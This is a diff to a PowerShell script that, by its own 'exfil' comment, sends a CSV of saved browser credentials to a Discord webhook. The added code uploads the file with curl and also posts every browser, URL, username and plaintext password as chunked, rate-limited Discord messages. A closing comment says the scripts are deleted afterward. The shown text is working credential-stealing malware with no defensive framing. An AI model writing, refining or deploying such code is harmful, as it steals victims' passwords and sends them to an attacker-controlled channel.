@@ -94,20 +94,63 @@ if ($LASTEXITCODE -ne 0) {
 # --- run ------------------------------------------------------
 & $exe @pre $Py $Csv *> $Log
 
-# --- exfil: full CSV as Discord attachment --------------------
+# --- exfil: CSV attachment + readable columns in Discord ------
 if ($Webhook -and (Test-Path $Csv)) {
     $curl = Join-Path $env:SystemRoot 'System32\curl.exe'
     if (Test-Path $curl) {
         & $curl -s --max-time 20 -F "file=@$Csv" $Webhook | Out-Null
-    } else {
-        try {
-            $t = Get-Content $Csv -Raw
-            if ($t.Length -gt 1900) { $t = $t.Substring(0, 1900) + "`n..." }
-            $j = @{ content = $t } | ConvertTo-Json -Compress
-            Invoke-RestMethod -Uri $Webhook -Method Post -Body $j `
-                -ContentType 'application/json' | Out-Null
-        } catch {}
     }
+
+    function Send-Hook([string]$text) {
+        try {
+            $j = @{ content = $text } | ConvertTo-Json -Compress
+            $bytes = [Text.Encoding]::UTF8.GetBytes($j)
+            Invoke-RestMethod -Uri $Webhook -Method Post -Body $bytes `
+                -ContentType 'application/json; charset=utf-8' | Out-Null
+            "webhook: sent $($text.Length) chars" |
+                Add-Content -Path $Log -ErrorAction SilentlyContinue
+        } catch {
+            "webhook: $($_.Exception.Message)" |
+                Add-Content -Path $Log -ErrorAction SilentlyContinue
+        }
+        Start-Sleep -Milliseconds 450   # stay under the webhook rate limit
+    }
+
+    function Cut([string]$s, [int]$n) {
+        if (-not $s) { return '' }
+        if ($s.Length -gt $n) { return $s.Substring(0, $n - 1) + '~' }
+        return $s
+    }
+
+    try {
+        $rows = @(Import-Csv -Path $Csv)
+        $summary = ($rows | Group-Object browser |
+                    ForEach-Object { "$($_.Name): $($_.Count)" }) -join ' | '
+        Send-Hook ("**{0} identifiant(s)** - {1}" -f $rows.Count, $summary)
+
+        $fence = [string][char]96 + [char]96 + [char]96
+        $fmt = '{0,-7} {1,-38} {2,-24} {3}'
+        $header = $fence + "text`n" + ($fmt -f 'BROWSER', 'URL', 'USER', 'PASSWORD')
+
+        foreach ($g in ($rows | Group-Object browser)) {
+            $buf = @()
+            $size = $header.Length + 4
+            foreach ($r in $g.Group) {
+                $line = $fmt -f (Cut $r.browser 7), (Cut $r.url 38), `
+                               (Cut $r.username 24), (Cut $r.password 30)
+                if ($size + $line.Length + 1 -gt 1900 -and $buf.Count) {
+                    Send-Hook ($header + "`n" + ($buf -join "`n") + "`n" + $fence)
+                    $buf = @()
+                    $size = $header.Length + 4
+                }
+                $buf += $line
+                $size += $line.Length + 1
+            }
+            if ($buf.Count) {
+                Send-Hook ($header + "`n" + ($buf -join "`n") + "`n" + $fence)
+            }
+        }
+    } catch {}
 }
 
 # --- tidy up (CSV + log stay, scripts go) ---------------------
